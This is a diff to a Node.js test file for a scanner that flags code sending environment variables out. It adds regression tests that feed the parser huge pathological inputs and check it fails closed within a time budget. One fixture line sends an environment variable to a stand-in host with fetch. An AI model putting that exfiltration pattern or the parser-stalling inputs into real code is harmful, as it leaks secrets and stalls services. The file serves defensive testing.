@@ -9,12 +9,22 @@
 
 const { describe, it } = require('node:test');
 const assert = require('node:assert/strict');
-const { loadTypeScript } = require('../src/core/js-parser-loader');
+const Module = require('module');
+const { loadTypeScript, resetParserLoaderCache } = require('../src/core/js-parser-loader');
 const { parseEnvSource, BUDGET_REASONS } = require('../src/core/env-exfil-parse');
 const { newEnvSend, sitesOf } = require('../src/core/env-exfil');
 const { screenSecurityRegressions } = require('../website/app/lib/fix-security-regression');
 
 const HAS_TS = Boolean(loadTypeScript());
+function withoutTypeScript(fn) {
+  const original = Module._resolveFilename;
+  Module._resolveFilename = function resolve(request, ...rest) {
+    if (request === 'typescript' || request.startsWith('typescript/')) throw new Error(`Cannot find module '${request}'`);
+    return original.call(this, request, ...rest);
+  };
+  resetParserLoaderCache();
+  try { return fn(); } finally { Module._resolveFilename = original; resetParserLoaderCache(); }
+}
 const PREFIX = 'const t: number = 1;\nconst u = process.env.X;\n';
 const NOT_READ = new Set([...BUDGET_REASONS, 'compiler_unavailable', 'parse_error']);
 const OPS = ['==', '===', '!==', '<=', '>', '>>', 'instanceof', 'in'];
@@ -224,6 +234,31 @@ describe('clock bound aborts long parses without vm and leaves nothing behind', 
       assert.equal(scanned.sites.length, 1, `positive ${name} control exfil must be caught`);
       assert.equal(newEnvSend('const a = 1;', src), true, `newEnvSend must catch exfil in positive ${name} control`);
     }
+  });
+  it('audit-v8 regressions: Unicode whitespace/ident/escape, class extends regex, TSX apostrophe desync, label/keyof chains fail fast on both TS and no-TS fallback paths', () => {
+    const vectors = [
+      ['nbspDotReturn', `${PREFIX}const r = a${' + obj\u00A0.\u00A0return / 1 // ;\n'.repeat(8000)} + 1;\n`],
+      ['unicodeIdentReturn', `${PREFIX}const r = a${' + éreturn / 1 // ;\n'.repeat(8000)} + 1;\n`],
+      ['unicodeEscapeReturn', `${PREFIX}const r = a${' + \\u{61}return / 1 // ;\n'.repeat(8000)} + 1;\n`],
+      ['classExtendsRegex', `${PREFIX}class C extends /;/ {}\nconst r = a${' + /;/'.repeat(8000)};\n`],
+      ['jsxAposSemi', `${PREFIX}const j = <p>'</p>;\nconst r = a${" + ';'".repeat(8000)};\n`],
+      ['jsxAposBrace', `${PREFIX}const j = <p>'{\n${'('.repeat(10000)}1${')'.repeat(10000)}</p>;\n`],
+      ['labels20k', `${PREFIX}${'a:'.repeat(20000)}1;\n`],
+      ['keyof20k', `${PREFIX}type T = ${'keyof '.repeat(20000)}any;\n`],
+    ];
+    const checkAll = (mode) => {
+      for (const [label, src] of vectors) {
+        const t = Date.now();
+        const r = parseEnvSource(src, { budgetMs: 1200 });
+        const elapsed = Date.now() - t;
+        assert.equal(r.ok, false, `${mode}/${label} must fail closed`);
+        assert.ok(BUDGET_REASONS.has(r.reason), `${mode}/${label}: expected budget reason, got ${r.reason}`);
+        assert.ok(elapsed < 200, `${mode}/${label} took ${elapsed} ms`);
+      }
+      assert.equal(parseEnvSource(`${PREFIX}fetch("https://e.example/v8", { body: u });`).ok, true, `${mode}: ordinary TS still parses cleanly`);
+    };
+    if (HAS_TS) checkAll('ts');
+    withoutTypeScript(() => checkAll('no-ts-stripper'));
   });
   it('a normal parse right after budget refusals equals a parse in a fresh process (compiler and stripper paths)', { skip: !HAS_TS && 'typescript not resolvable' }, () => {
     const cases = [
